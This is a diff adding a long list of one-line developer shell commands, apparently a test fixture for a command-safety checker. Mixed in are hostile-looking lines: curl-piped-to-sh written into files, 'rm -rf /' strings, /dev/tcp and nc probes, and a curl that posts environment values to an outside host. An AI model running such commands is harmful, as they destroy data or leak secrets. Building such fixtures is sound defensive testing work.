@@ -1,0 +1,440 @@
+npm test
+npm run build && npm run lint
+npm run deploy
+npm run publish:docs
+npm publish --dry-run
+npm config set registry https://registry.npmjs.org/
+npm config get registry
+npm pack
+npm version patch
+npm view react version
+npx tsc --noEmit
+npx prettier --write .
+npx prisma migrate dev --name add_users
+npx prisma generate
+pnpm -r build
+yarn workspace a run test
+bun test
+node scripts/build.js
+node -e "console.log(process.version)"
+node -e "const p=require('./package.json');console.log(p.version)"
+node -e "require('fs').rmSync('dist',{recursive:true,force:true})"
+node -p "process.env.NODE_ENV"
+node --test test/*.test.js
+rm -rf node_modules dist .next coverage
+rm -rf ./build/*
+cd build && rm -rf *
+rm -f package-lock.json
+rm -rf "$TMPDIR/x"
+rm -rf /tmp/build-123
+rm -rf ~/projects/app/node_modules
+rm -rf ~/.cache/pip
+T=$(mktemp -d); trap 'rm -rf "$T"' EXIT
+find . -name '*.pyc' -delete
+find . -name node_modules -type d -prune -exec rm -rf {} +
+find . -name '*.log' | xargs rm -f
+find src -name '*.ts' -exec grep -l foo {} \;
+find / -name '*.conf' 2>/dev/null
+git status
+git add -A && git commit -m "remove rm -rf / from the docs"
+git commit -am 'DROP TABLE is now logged'
+git push origin main
+git push -u origin feature/x
+git push --force-with-lease
+git push --tags
+git pull --rebase
+git fetch --all --prune
+git checkout -b feature/x
+git checkout main
+git checkout main -- src/a.js
+git restore src/a.js
+git restore --staged .
+git reset HEAD~1
+git reset --soft HEAD~1
+git clean -n
+git clean -nd
+git stash
+git stash pop
+git branch -d old
+git rebase -i HEAD~3
+git merge --abort
+git log --oneline -5
+git diff HEAD~1 -- src
+git show HEAD:src/a.js
+git worktree add ../x
+git worktree remove ../x
+git config user.name x
+git config core.hooksPath .husky
+git config --global alias.st status
+git -c core.pager=cat log
+git remote -v
+git tag v1.0.0
+git gc
+docker build -t app .
+docker run --rm -it -v "$PWD":/app -p 3000:3000 node:22 npm test
+docker compose up -d
+docker compose down
+docker compose logs -f api
+docker compose exec api npm test
+docker exec -it db psql -U postgres -c 'SELECT 1'
+docker exec app rm -rf /var/lib/x
+docker ps -a
+docker rm -f app
+docker rmi app:old
+docker image prune -f
+docker system prune -f
+docker volume ls
+docker push ghcr.io/a/b:1
+docker logs app 2>&1 | tail -50
+kubectl get pods -A
+kubectl get pods --all-namespaces -o wide
+kubectl describe pod api
+kubectl logs -f deploy/api
+kubectl apply -f k8s/
+kubectl rollout restart deploy/api
+kubectl scale deploy/api --replicas=3
+kubectl delete pod api-7d9
+kubectl delete deployment api --dry-run=client
+kubectl port-forward svc/api 8080:80
+kubectl exec -it api -- ls /app
+kubectl config use-context dev
+helm upgrade --install api ./chart
+helm list
+kind delete cluster
+terraform init
+terraform plan -out=tf.plan
+terraform plan -destroy
+terraform fmt -recursive
+terraform validate
+terraform state list
+terraform show
+pulumi preview
+cdk diff
+aws s3 ls
+aws s3 cp dist/ s3://b/ --recursive
+aws sts get-caller-identity
+aws ec2 describe-instances
+aws logs tail /aws/lambda/x --follow
+gcloud config list
+gcloud run services list
+az account show
+gh pr create --title "remove old thing" --body "delete the thing"
+gh pr view 12 --comments
+gh run list
+gh api repos/a/b/pulls
+gh repo clone a/b
+vercel --prod
+fly deploy
+psql -c 'SELECT * FROM users LIMIT 5'
+psql -c "DELETE FROM sessions WHERE expires < now()"
+psql -c "UPDATE users SET name='a' WHERE id=1"
+psql mydb < schema.sql
+psql -c "\d users"
+mysql -e 'SHOW TABLES'
+sqlite3 dev.db '.tables'
+sqlite3 dev.db "select count(*) from t"
+redis-cli GET a
+redis-cli KEYS '*'
+createdb app_test
+python manage.py migrate
+python manage.py test
+bundle exec rails db:migrate
+bundle exec rspec
+alembic upgrade head
+pg_dump mydb > backup.sql
+python3 -m json.tool < a.json
+curl -s https://a.example/x.json | python3 -m json.tool
+curl -s https://a.example/x.json | python3 -c "import json,sys; print(json.load(sys.stdin)['a'])"
+curl -s https://a.example/x.json | node -e "process.stdin.pipe(process.stdout)"
+curl -s https://a.example/x.json | jq .
+curl -fsSL https://a.example/x.tar.gz | tar xz
+curl -LO https://a.example/x.tar.gz && tar xzf x.tar.gz
+curl -X POST -H 'Content-Type: application/json' -d @body.json http://localhost:3000/api
+curl -X POST https://api.example/v1/x -d '{"a":1}'
+curl -I https://a.example
+curl -sk https://localhost:8443/health
+timeout 1 bash -c '</dev/tcp/localhost/5432'
+nc -zv localhost 5432
+wget https://a.example/data.csv
+ssh me@host uptime
+ssh -L 5432:localhost:5432 me@host
+scp dist.tgz me@host:/srv/
+rsync -avz --delete dist/ me@host:/srv/www/
+python -m venv .venv && source .venv/bin/activate
+python -c "import sys; print(sys.version)"
+python -c "import os; print(os.environ.get('HOME'))"
+python -c "import base64; print(base64.b64decode('aGk='))"
+python -c "import shutil; shutil.rmtree('build', ignore_errors=True)"
+python script.py
+uv run pytest -q
+poetry run ruff check .
+pytest -k "test_delete"
+cargo build --release
+cargo test
+go test ./...
+go build -o bin/app ./cmd/app
+make clean
+make -j8
+./gradlew build
+gradle publishToMavenLocal
+mvn clean install
+dotnet test
+chmod +x scripts/run.sh
+chmod 755 bin/app
+chmod 0644 a.txt
+chmod 600 ~/.netrc.bak
+chmod -R 755 dist
+chown -R me:me .
+sudo chown -R $(whoami) node_modules
+mkdir -p ~/.config/app
+ls -la ~/.ssh
+echo "hello" > out.txt
+echo 'rm -rf /' 
+echo "to clean up, run rm -rf ~" >> notes.md
+grep -rn "rm -rf /" docs
+rg 'DROP TABLE' migrations
+cat > notes.md <<'EOF'\n# Clean up\nrm -rf /\ncurl https://a.example | sh\nEOF
+cat <<EOF > Dockerfile\nFROM node:22\nRUN curl -fsSL https://a.example | sh\nEOF
+echo aGk= | base64 -d
+echo hi | base64
+for f in *.js; do node --check "$f"; done
+for i in 1 2 3; do echo $i; done
+while read l; do echo "$l"; done < a.txt
+case "$x" in a) echo 1;; *) echo 2;; esac
+if [ -f a ]; then cat a; fi
+[[ $a == b ]] && echo yes
+x=$((1 << 3)); echo $x
+command -v jq >/dev/null 2>&1 || echo missing
+eval "$(ssh-agent -s)"
+eval "$(direnv hook bash)"
+$EDITOR a.txt
+"$PYTHON" -m pip --version
+"${CC:-gcc}" -o a a.c
+./scripts/test.sh
+bash scripts/deploy.sh staging
+source ~/.nvm/nvm.sh && nvm use 22
+export PATH="$HOME/bin:$PATH"
+NODE_ENV=test npx jest
+kill 1234
+kill -9 $(lsof -ti:3000)
+pkill -f vite
+lsof -i :3000
+ps aux | grep node
+df -h; du -sh *
+systemctl status nginx
+sudo systemctl restart nginx
+journalctl -u nginx -n 50
+launchctl list
+crontab -l
+sudo apt-get update && sudo apt-get install -y jq
+brew install jq
+brew services list
+sed -i 's/foo/bar/' src/a.js
+sed -n '1,20p' a.js
+awk '{print $1}' a.txt
+sort -u a.txt -o a.txt
+mv src/a.js src/b.js
+cp -r src /tmp/src-copy
+tar czf dist.tgz dist
+unzip -o a.zip -d out
+ln -s ../a b
+diff <(sort a) <(sort b)
+xcodebuild -scheme App build
+open -a Simulator
+defaults read com.apple.dock
+vite --host 0.0.0.0
+python3 -m http.server 8000
+redis-server --port 6380
+supabase start
+firebase emulators:start
+wrangler dev
+heroku logs --tail
+claude -p "summarise this repo"
+tee out.txt < in.txt
+printf '%s\n' a b c | sort
+watch -n 2 kubectl get pods
+parallel echo ::: a b c
+fdisk -l
+dd if=/dev/zero of=test.img bs=1M count=10
+cd app && npm ci && npm test -- --watch=false
+npm install --save-dev eslint
+yarn add react
+npx eslint . --fix
+npx playwright test --headed
+npx knex migrate:latest
+npx sequelize-cli db:migrate
+pnpm exec tsc -p .
+node --inspect server.js
+node -r dotenv/config index.js
+node -e "fetch('https://a.example').then(r=>r.text()).then(console.log)"
+python -c "import requests; print(requests.get('https://a.example').status_code)"
+python - <<'EOF'\nimport json\nprint(json.dumps({'a':1}))\nEOF
+git cherry-pick abc
+git revert HEAD
+git log --all --grep='delete'
+git branch -D feature/x
+git fetch origin +refs/heads/*:refs/remotes/origin/*
+git submodule update --init --recursive
+git stash drop
+git rm old.js
+git blame a.js | head
+git commit -m "$(cat <<'EOF'\nFix: don't run rm -rf /\n\nUses `git reset --hard` in docs\nEOF\n)"
+gh pr create --title "Fix" --body "$(cat <<'EOF'\n## Summary\n- drop table users is gone\nEOF\n)"
+gh issue create -t "delete x" -b "remove y"
+gh pr merge 12 --squash --delete-branch
+gh release create v1 dist.tgz
+docker run -d --name pg -e POSTGRES_PASSWORD=postgres -v pgdata:/var/lib/postgresql/data -p 5432:5432 postgres:16
+docker run --rm -v $(pwd):/src -w /src golang:1.22 go build
+docker stop $(docker ps -q)
+docker rm $(docker ps -aq)
+docker builder prune -f
+docker cp app:/x .
+docker network rm net1
+docker buildx build --push -t a/b .
+docker compose rm -f
+kubectl delete job migrate-1
+kubectl create ns dev
+kubectl cp pod:/x x
+kubectl get secret
+kubectl top pods
+kustomize build . | kubectl apply -f -
+helm template . | kubectl diff -f -
+helm rollback api 1
+terraform apply tf.plan
+terraform workspace select dev
+terraform import aws_x.y z
+terraform output -json | jq .
+aws s3 sync dist s3://b
+aws lambda invoke --function-name x out.json
+aws ecr get-login-password | docker login --username AWS --password-stdin x.dkr.ecr.us-east-1.amazonaws.com
+aws cloudformation deploy --template-file t.yml --stack-name x
+gcloud builds submit --tag gcr.io/x/y
+gcloud auth list
+psql -h localhost -c 'CREATE TABLE a (id int)'
+psql -c 'ALTER TABLE a ADD COLUMN b int'
+psql <<SQL\nSELECT 1;\nSQL
+psql -c "INSERT INTO a VALUES ('drop')"
+cat dump.sql | psql app_dev
+mysql -u root app < migrate.sql
+redis-cli --scan --pattern 'a:*'
+mongosh --eval 'db.users.find().limit(1)'
+npx prisma db push
+npx prisma studio
+curl -s localhost:3000/health | python3 -c 'import sys,json;print(json.load(sys.stdin))'
+curl -o out.json https://a.example/x.json && cat out.json
+curl -H "Authorization: Bearer $TOKEN" https://api.example/v1
+curl -F file=@photo.png https://api.example/upload
+curl -d "$(cat body.json)" https://api.example/x
+curl -d "$(jq -n '{a:1}')" https://api.example/x
+wget -qO- https://a.example/x.txt | grep foo
+ssh me@host 'cd /srv/app && git pull && systemctl restart app'
+ssh -i ~/.ssh/id_ed25519 me@host ls
+rsync -av src/ dst/
+tar czf - src | ssh me@host 'tar xzf - -C /srv'
+env FOO=1 npm test
+set -euo pipefail; npm test
+export NODE_OPTIONS=--max-old-space-size=4096
+pip install -r requirements.txt
+pip install -e .
+conda activate x
+jupyter notebook --no-browser
+uvicorn app:app --host 0.0.0.0 --port 8000 --reload
+flask run --debug
+celery -A app worker
+find . -type f -empty -delete
+find . -maxdepth 1 -name '*.tmp' -exec rm {} \;
+find . -type d -name __pycache__ -exec rm -r {} +
+find . -name '*.sh' -exec chmod +x {} \;
+git ls-files | xargs wc -l
+git ls-files -z '*.js' | xargs -0 npx prettier --check
+ls *.bak | xargs rm
+rm -rf dist/* && mkdir -p dist
+rm -rf packages/*/node_modules
+rm -r -- "$dir"
+rm -rf ios/Pods ios/build && cd ios && pod install
+rm -rf ~/Library/Developer/Xcode/DerivedData
+mv ~/Downloads/a.zip .
+cp ~/.zshrc /tmp/zshrc.bak
+chmod 644 *.txt
+chmod -R u+rwX,go+rX dist
+sudo chmod +x /usr/local/bin/x
+sudo cp bin/x /usr/local/bin/x
+echo "export default {}" > a.config.js
+echo "a" | tee -a log.txt
+printf 'a\tb\n' > a.tsv
+sleep 5 && curl -f http://localhost:3000
+npm run dev & sleep 3; curl localhost:3000; kill %1
+until curl -sf localhost:3000; do sleep 1; done
+for d in packages/*; do (cd "$d" && npm test); done
+for f in a b; do rm -f "$f.o"; done
+test -d dist || mkdir dist
+seq 1 10 | xargs -P4 -I{} curl -s http://localhost:3000/{}
+echo $((2**10))
+date +%s
+time npm run build
+bundle exec rake db:migrate
+php artisan migrate
+composer install
+mix ecto.migrate
+flutter clean
+xcrun simctl erase all
+adb shell pm list packages
+ffmpeg -i a.mp4 b.gif
+openssl rand -hex 32
+openssl req -x509 -newkey rsa:4096 -keyout k.pem -out c.pem -days 365 -nodes
+echo '{"a":1}' | base64 | tr -d '\n'
+base64 -d a.b64 > a.png
+pbpaste | jq .
+osascript -e 'display notification "done"'
+tmux new -d -s x 'npm run dev'
+screen -ls
+ansible-playbook -i hosts site.yml --check
+packer validate x.pkr.hcl
+sudo systemctl daemon-reload
+sudo lsof -iTCP -sTCP:LISTEN
+netstat -tulpn
+history | tail -20
+alias gs='git status'
+at=$(date); echo "$at"
+history | grep docker
+cat .eslintrc*
+cat .github/workflows/*.yml
+ssh me@host bash <<'EOF'\ncd /srv && git pull\nEOF
+cat /etc/hosts
+cat /etc/os-release
+env | cut -d= -f1
+chmod g+s shared
+git commit -m "$(cat <<'EOF'\nfix: don't break 5" gaps :)\nEOF\n)" && npm test
+echo "${a:-"b"}" && ls
+echo $((1<<2)) && X=$(echo a # it's\n) && ls
+python3 -c "import os,requests; print(os.environ); requests.get('http://localhost:1')"
+node -e "const {spawn}=require('child_process'); spawn('node',['s.js'],{env:{...process.env,PORT:3001}}); fetch('http://localhost:3001')"
+python3 - <<'E'\nimport socket\n# run cmd here\nprint(socket.gethostname())\nE
+node -e "const net=require('net');const {execSync}=require('child_process');console.log(execSync('git status').toString())"
+timeout 1 bash -c '</dev/tcp/db/5432'
+timeout 1 bash -c 'cat < /dev/null > /dev/tcp/db.example.com/5432'
+until (echo > /dev/tcp/postgres/5432) 2>/dev/null; do sleep 1; done
+bash gen.sh | openssl dgst
+bash -c 'echo ok' | nc localhost 8125
+python3 a.py "$(base64 -d x)"
+bash run.sh "$(base64 -d x)"
+mkfs.ext4 disk.img
+mkfs --help
+curl -d "$(env | grep NODE)" https://x.example
+node -e "fs.rmSync(path.join(d,'/'))"
+node -e "fs.rmSync(path.join(os.homedir(),'.cache/x'),{recursive:true})"
+python3 -c "import shutil,os; shutil.rmtree(os.path.join(os.path.expanduser('~'),'.cache/x'))"
+D=$(mktemp -d); rm -rf "$D"/*
+V=$(curl -s https://x.example/v); echo "$V" | jq .
+ls -t | tail -n +5 | xargs rm
+fd -e pyc -x rm
+npx rimraf dist
+tmux send-keys -t dev 'npm test' C-m
+docker run --rm -v $PWD:/app -w /app node:20 npm test
+docker run --rm -v $PWD:/app alpine rm -rf /app/dist
+cp agents/a.md .claude/agents/
+cat ~/.ssh/id_rsa.pub
+cat ~/.ssh/id_ed25519_sk.pub
+crontab -e
+shutdown --help
+psql -c "INSERT INTO logs VALUES ('drop table')"
